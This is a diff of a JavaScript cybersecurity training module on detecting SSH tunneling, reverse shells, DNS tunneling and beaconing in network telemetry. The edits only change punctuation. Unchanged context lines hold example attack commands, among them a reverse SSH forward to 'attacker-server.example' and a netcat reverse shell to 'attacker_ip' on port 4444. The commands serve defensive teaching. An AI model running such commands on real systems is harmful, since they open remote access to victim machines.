@@ -125,14 +125,14 @@ const tunnelingRoom = {
         `**Why the network evidence looks almost identical regardless of forwarding mode**\n\n` +
         `From a pure flow-log perspective, all three modes look like exactly what they are at the transport layer: one long-lived, encrypted TCP connection on port 22 (or, as covered later in this room, sometimes a non-standard port chosen deliberately to blend in). The forwarding TYPE and DIRECTION are not visible in the flow record at all. This is exactly why process-creation telemetry (the actual command line used to invoke ssh or plink, which explicitly states -L, -R, or -D and the exact ports involved) is essential to fully understand what a suspicious long-lived SSH connection is actually being used for. Read those command lines carefully: the numbers inside the -L, -R or -D specification are the forwarded ports, while a separate option (-p in ssh, -P in plink) sets the port the SSH server listens on, and that separate port is the destination port a firewall records for the outer connection.`,
       codeExample:
-        "SSH FORWARDING MODES -- SYNTAX AND DIRECTION\n" +
+        "SSH FORWARDING MODES: SYNTAX AND DIRECTION\n" +
         "=======================================================\n" +
         "-L (local forward)\n" +
         "  ssh -L 8080:internal-app:80 jumpbox.example.com\n" +
         "  Local:8080 --tunnel--> jumpbox --> internal-app:80\n" +
         "  Use: reach a REMOTE service from HERE\n" +
         "\n" +
-        "-R (remote forward) -- THE DANGEROUS DIRECTION\n" +
+        "-R (remote forward): THE DANGEROUS DIRECTION\n" +
         "  ssh -R 3389:127.0.0.1:3389 attacker-server.example\n" +
         "  attacker-server:3389 --tunnel--> HERE:127.0.0.1:3389\n" +
         "  Use: expose a LOCAL service to a REMOTE listener --\n" +
@@ -149,7 +149,7 @@ const tunnelingRoom = {
         "=======================================================\n" +
         "One long-lived, encrypted TCP connection on port 22 (or a\n" +
         "chosen alternate port). Forwarding TYPE and DIRECTION are\n" +
-        "invisible at the flow layer -- process-creation telemetry\n" +
+        "invisible at the flow layer: process-creation telemetry\n" +
         "(the actual command line) is what reveals -L vs -R vs -D.\n" +
         "=======================================================",
       checkpoint: {
@@ -200,7 +200,7 @@ const tunnelingRoom = {
         `**What this looks like in a flow log**\n\n` +
         `A classic netcat-style reverse shell (nc -e /bin/bash attacker_ip 4444, or the fileless PowerShell/Python equivalents that avoid a literal -e flag but accomplish the same thing) produces a connection with a distinctive shape: NOT a clean, protocol-conforming HTTP/TLS/SSH negotiation at all if run in its simplest raw-netcat form, a genuinely interactive, irregular byte pattern over time (bursts corresponding to individual commands typed and their output, rather than either a clean request/response HTTP shape or a steady, high-volume bulk-transfer shape), and, often, a listener/connection on a port with no legitimate registered service association at all (4444 is the long-standing, extremely well-known default Metasploit listener port specifically because it was never claimed by any standard service). More sophisticated reverse shells deliberately wrap themselves in legitimate-looking HTTPS traffic specifically to blend in and avoid exactly this kind of raw-protocol fingerprinting, which is exactly why the beaconing-math and living-off-the-land-tooling readings later in this room matter as much as recognizing a raw, unencrypted reverse shell does.`,
       codeExample:
-        "BIND SHELL vs REVERSE SHELL -- WHY REVERSE WINS\n" +
+        "BIND SHELL vs REVERSE SHELL: WHY REVERSE WINS\n" +
         "=======================================================\n" +
         "BIND SHELL\n" +
         "  Victim listens -> Attacker connects IN\n" +
@@ -209,7 +209,7 @@ const tunnelingRoom = {
         "\n" +
         "REVERSE SHELL\n" +
         "  Victim connects OUT -> Attacker's listener receives it\n" +
-        "  Requires only an OUTBOUND connection -- permitted far\n" +
+        "  Requires only an OUTBOUND connection: permitted far\n" +
         "  more liberally in almost every real environment\n" +
         "=======================================================\n\n" +
         "CLASSIC RAW NETCAT REVERSE SHELL\n" +
@@ -227,7 +227,7 @@ const tunnelingRoom = {
         "Attacker -> SOCKS via Host A -> Host B (new pivot) ->\n" +
         "  SOCKS via Host B -> Host C -> ...\n" +
         "  Each hop only sees its own immediate predecessor/\n" +
-        "  successor -- true origin gets harder to trace at any\n" +
+        "  successor: true origin gets harder to trace at any\n" +
         "  single observation point as the chain grows\n" +
         "=======================================================",
       checkpoint: {
@@ -285,7 +285,7 @@ const tunnelingRoom = {
         "=======================================================\n" +
         "Per round trip:  tens to ~hundreds of usable payload bytes\n" +
         "Realistic sustained throughput: a few KB/minute up to a\n" +
-        "  few KB/second (tuned tools) -- tens of MB/hour at best\n" +
+        "  few KB/second (tuned tools): tens of MB/hour at best\n" +
         "  -> fits: small C2 commands, slow patient exfiltration\n" +
         "  -> does NOT fit: large/fast file exfiltration (look for\n" +
         "     an upload-shaped TCP flow or fast HTTP(S) POST instead)\n" +
@@ -328,10 +328,10 @@ const tunnelingRoom = {
         "  borderline value (47) is consistent with network jitter\n" +
         "  ON TOP of the beacon's own configured jitter. This tight\n" +
         "  clustering, sustained over many samples, is the beacon\n" +
-        "  signature -- genuine human browsing would NOT produce\n" +
+        "  signature: genuine human browsing would NOT produce\n" +
         "  nine deltas this consistently bounded.\n" +
         "=======================================================\n\n" +
-        "BEACON SCORE -- WHAT FEEDS INTO IT\n" +
+        "BEACON SCORE: WHAT FEEDS INTO IT\n" +
         "=======================================================\n" +
         "[+] Low variance of deltas relative to the mean interval\n" +
         "[+] High repetition count (more samples = more confidence)\n" +
@@ -503,19 +503,19 @@ const tunnelingRoom = {
         "THE SIX-STEP TUNNELING INVESTIGATION SEQUENCE\n" +
         "=======================================================\n" +
         "1. Process ancestry + full command line (if available)\n" +
-        "   -- reveals -L/-R/-D, the tool, and its exact args\n" +
+        "  - reveals -L/-R/-D, the tool, and its exact args\n" +
         "2. Destination reputation + rarity\n" +
-        "   -- first-seen? by how many hosts, how often?\n" +
+        "  - first-seen? by how many hosts, how often?\n" +
         "3. Connection duration + byte pattern\n" +
-        "   -- short/transactional, long-lived interactive, or\n" +
+        "  - short/transactional, long-lived interactive, or\n" +
         "      beacon-shaped (small, consistent, repeating)?\n" +
         "4. DNS + TLS metadata\n" +
-        "   -- SNI, JA3/JA3S, preceding DNS anomalies\n" +
+        "  - SNI, JA3/JA3S, preceding DNS anomalies\n" +
         "5. Correlate with other activity on the same host/account\n" +
-        "   -- phishing click, odd auth event, dropped file, etc.\n" +
+        "  - phishing click, odd auth event, dropped file, etc.\n" +
         "6. Check for a documented, legitimate explanation\n" +
-        "   -- it_verify_result: confirmed -> likely BTP\n" +
-        "   -- it_verify_result: unverified/none found -> escalate\n" +
+        "  - it_verify_result: confirmed -> likely BTP\n" +
+        "  - it_verify_result: unverified/none found -> escalate\n" +
         "=======================================================",
       checkpoint: {
         question:
